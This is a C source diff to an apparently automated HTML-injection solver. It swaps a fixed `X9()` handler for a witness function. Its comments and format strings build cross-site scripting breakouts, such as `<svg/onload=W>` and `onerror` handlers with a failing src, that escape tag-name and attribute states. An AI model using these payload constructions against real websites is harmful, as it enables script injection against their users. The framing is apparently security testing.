@@ -2,6 +2,7 @@
    Every state named below is WHATWG HTML §13.2.5 (https://html.spec.whatwg.org/multipage/parsing.html); the
    escape for each is that state's own exit transition, not a vector chosen beside it. */
 #include "solver/solve_html.h"
+#include "solver/solve.h"
 #include "check.h"
 #include <lexbor/html/html.h>
 #include <lexbor/dom/dom.h>
@@ -231,7 +232,7 @@ static int has_attribute(lxb_dom_element_t *el, const char *name) {
    ITS SEPARATOR IS CHOSEN THE SAME WAY THE ATTRIBUTE ESCAPES CHOOSE THEIRS, off the same §13.2.5 transition
    pair: §13.2.5.8 "Tag name state" leaves on whitespace to §13.2.5.32 "Before attribute name state" AND on
    U+002F SOLIDUS to §13.2.5.40 "Self-closing start tag state", whose "Anything else" is a parse error that
-   RECONSUMES in the before attribute name state — so `<svg/onload=X9()>` is the spelling for a source that
+   RECONSUMES in the before attribute name state — so `<svg/onload=W>` (W the witness, solve.h) is the spelling for a source that
    cannot carry a space. Answers 0 when no spelling of it survives this source, which is a search that has not
    solved and not a capability that is missing. */
 static int firing_element(char *b, size_t n, const SolveDelivered *d) {
@@ -245,7 +246,7 @@ static int firing_element(char *b, size_t n, const SolveDelivered *d) {
            "THE minimal firing element, so a row inserted without moving the count makes each constructed "
            "breakout name an element whose handler waits on a resource nothing has broken");
     if (!sep || !solve_delivered_byte(d, '<') || !solve_delivered_byte(d, '>')) { b[0] = 0; return 0; }
-    k = snprintf(b, n, "<%s%s%s=X9()>", AUTOFIRE[0].tag, sep, AUTOFIRE[0].event);
+    k = snprintf(b, n, "<%s%s%s=%s>", AUTOFIRE[0].tag, sep, AUTOFIRE[0].event, solve_witness());
     CHECK(k > 0 && (size_t)k < n, "solve_html: the firing element did not fit its buffer");
     return 1;
 }
@@ -419,13 +420,13 @@ static HoleState attr_state_of(const char *witness, size_t at) {
    (`<div{hole}>`) the element stays the page's unknown one, so that door is the `>` above and nothing else.
    THE SOLIDUS SPELLING QUOTES ITS VALUES AND THE WHITESPACE ONE DOES NOT, which is measured against the real
    parser rather than assumed: §13.2.5.38 "Attribute value (unquoted) state" appends the solidus as "anything
-   else", so `/src=x/onerror=X9()/x9pad` puts every byte after the FIRST solidus inside one unquoted `src` —
+   else", so `/src=x/onerror=W/x9pad` puts every byte after the FIRST solidus inside one unquoted `src` —
    only §13.2.5.39 "After attribute value (quoted) state" gives the solidus back its separator meaning.
    AND EVERY SPELLING ENDS ON A BARE FILLER NAME, because the page's own bytes follow the hole and the one
    that breaks the escape is `=`: a template `<img data-{hole}="v">` leaves `="v"` immediately behind the
    injected handler, §13.2.5.38 appends the `=` and both quotes to the value, and the handler becomes
-   `X9()="v"` — an invalid assignment target, which throws before it calls anything. A trailing `x9pad` takes
-   that `="v"` as its own value and the handler stays exactly `X9()`.
+   `W="v"` — an invalid assignment target, which throws before it calls anything. A trailing `x9pad` takes
+   that `="v"` as its own value and the handler stays exactly `W`.
    THERE IS NO "THE HOLE IS THE RESOURCE" ARM here, unlike the value escape below, and that is a property of
    the state rather than an omission: the name this state is building CONTAINS the locator, so it is never
    equal to `src`/`href`/`data` and the page's own resource is never the attribute the payload sits in. */
@@ -445,8 +446,8 @@ static int construct_name(HoleState st, const Locate *lo, const SolveDelivered *
     CHECK(k > 0 && (size_t)k < sizeof tail, "solve_html: the escape's filler attribute did not fit");
     if (st == HOLE_TAG_NAME) {
         if (!lo->owns_tag_name) return n;
-        emit_one(emit, user, &n, d, "%s%s%s=%sX9()%s%s",
-                 AUTOFIRE[0].tag, sep, AUTOFIRE[0].event, vq, vq, tail);
+        emit_one(emit, user, &n, d, "%s%s%s=%s%s%s%s",
+                 AUTOFIRE[0].tag, sep, AUTOFIRE[0].event, vq, solve_witness(), vq, tail);
         return n;
     }
     af = autofire_of(lo->tag, lo->tag_n);
@@ -455,20 +456,20 @@ static int construct_name(HoleState st, const Locate *lo, const SolveDelivered *
     res = AUTOFIRE[af].resource;
     if (!res) {
         /* Fires on insertion alone — the handler is the whole escape. */
-        emit_one(emit, user, &n, d, "%s%s=%sX9()%s%s", sep, ev, vq, vq, tail);
+        emit_one(emit, user, &n, d, "%s%s=%s%s%s%s", sep, ev, vq, solve_witness(), vq, tail);
     } else if (!has_attribute(lo->el, res)) {
         /* THE ELEMENT NEEDS A RESOURCE AND HAS NONE, so the escape supplies one that fails. Where it already
            carries one, §13.2.5.33's own duplicate-attribute rule removes ours from the token and the page's
            still loads, so there is nothing to emit and the search is honestly short one spelling. */
-        emit_one(emit, user, &n, d, "%s%s=%sx%s%s%s=%sX9()%s%s",
-                 sep, res, vq, vq, sep, ev, vq, vq, tail);
+        emit_one(emit, user, &n, d, "%s%s=%sx%s%s%s=%s%s%s%s",
+                 sep, res, vq, vq, sep, ev, vq, solve_witness(), vq, tail);
     }
     return n;
 }
 
 static int construct(HoleState st, const Locate *lo, const SolveDelivered *d, const SolveJoint *j,
                      const char *witness, size_t at, SolveHtmlEmit emit, void *user) {
-    char fire[96], tail[64];
+    char fire[160], tail[64];
     const char *q, *sep, *vq, *ev, *res, *need, *seps[2];
     int n = 0, af, have_fire;
 
@@ -566,12 +567,12 @@ static int construct(HoleState st, const Locate *lo, const SolveDelivered *d, co
         }
         if (!res) {
             /* Fires on insertion alone — the handler is the whole escape. */
-            emit_one(emit, user, &n, d, "%s%s%s=%sX9()%s%s", q, sep, ev, vq, vq, tail);
+            emit_one(emit, user, &n, d, "%s%s%s=%s%s%s%s", q, sep, ev, vq, solve_witness(), vq, tail);
         } else if (name_is(lo->attr, lo->attr_n, res)) {
             /* THE HOLE IS THE RESOURCE, so the payload's own leading byte breaks it — §@S: `onerror` on an EMPTY
                src never errors, so an escape that leaves the value empty fires nothing and would be recorded as a
                search that failed for the wrong reason. */
-            emit_one(emit, user, &n, d, "x%s%s%s=%sX9()%s%s", q, sep, ev, vq, vq, tail);
+            emit_one(emit, user, &n, d, "x%s%s%s=%s%s%s%s", q, sep, ev, vq, solve_witness(), vq, tail);
         } else if (!has_attribute(lo->el, res)) {
             /* THE ELEMENT NEEDS A RESOURCE AND HAS NONE, so the escape SUPPLIES one that fails. This is the case a
                rule reading "only where the hole sits in that very attribute" refused, and refusing it is what left
@@ -579,8 +580,8 @@ static int construct(HoleState st, const Locate *lo, const SolveDelivered *d, co
                not load, and an element carrying no src yet is one this escape may give a src to. Where it already
                carries one, §13.2.5.33's duplicate-attribute rule discards ours and the page's still loads — which
                is why the question is asked of the element and not assumed either way. */
-            emit_one(emit, user, &n, d, "%s%s%s=%sx%s%s%s=%sX9()%s%s",
-                     q, sep, res, vq, vq, sep, ev, vq, vq, tail);
+            emit_one(emit, user, &n, d, "%s%s%s=%sx%s%s%s=%s%s%s%s",
+                     q, sep, res, vq, vq, sep, ev, vq, solve_witness(), vq, tail);
         }
     }
     return n;
